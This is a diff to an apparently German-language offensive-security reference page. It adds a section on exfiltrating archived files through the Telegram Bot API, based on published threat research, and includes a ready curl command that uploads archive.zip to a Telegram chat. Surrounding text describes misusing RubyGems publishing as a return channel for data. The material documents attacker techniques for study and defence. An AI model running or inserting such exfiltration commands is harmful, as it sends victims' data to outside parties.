@@ -292,6 +292,18 @@ Notes:
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
+## <span class="translation-source-anchor" id="telegram-bot-api-file-upload"></span>Datei-Upload über die Telegram Bot API
+
+Bereitgestellte Dateien können archiviert und über HTTPS mit der Methode `sendDocument` der Bot API an einen Telegram-Chat gesendet werden. Im zitierten Fall wurde dieser Kanal zur Exfiltration von Archiven verwendet.<sup>[[16]](#references)[[17]](#references)</sup>
+
+Der Absender benötigt ein gültiges Bot-Token und einen Ziel-Chat, in dem der Bot Nachrichten senden kann. Gib den Chat als `chat_id` und das lokale Archiv als Feld `document` vom Typ multipart/form-data an. Die gehostete API begrenzt Dokumente derzeit auf 50 MB. Prüfe das JSON-Feld `ok`, um zwischen Erfolg und einem API-Fehler zu unterscheiden.<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
+
 ## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Registry-Artefakte als Rückkanal
 
 Wenn Code bereits in einem Build- oder Dokumentations-Worker ausgeführt wird und sich bei einer Paket-Registry authentifizieren kann, kann die Registry selbst als Rückkanal dienen. In den GemStuffer-Beispielen erstellte eine Payload ein **neues Gem** mit abgerufenen Antwortdateien und versuchte, es über RubyGems' `/api/v1/gems` hochzuladen; eine andere schrieb die abgerufene Antwort in `README.md`, entfernte ihren `.yardopts`-Loader, und versuchte, eine **neue Version desselben Gems** zu veröffentlichen. Dies unterscheidet sich von einem Hook zur Installationszeit und erfordert gültige Veröffentlichungszugangsdaten sowie ausgehenden Zugriff auf die Registry.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
@@ -673,5 +685,6 @@ Füge den Text anschließend per Copy-and-paste in die Windows-Shell ein. Darauf
 - [13] [JFrog Security Research – Analyse von GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org-API – Gem- und Webhook-Methoden](https://guides.rubygems.org/rubygems-org-api/)
 - [15] [Bitdefender – 3AM trifft europäische Schulen](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [16] [Virus Bulletin – Gorbag: Orks an der Grenze (Whitepaper)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research – Gorbag: Orks an der Grenze sammeln Informationen aus der Ukraine](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Telegram Bot API – sendDocument](https://core.telegram.org/bots/api#senddocument)
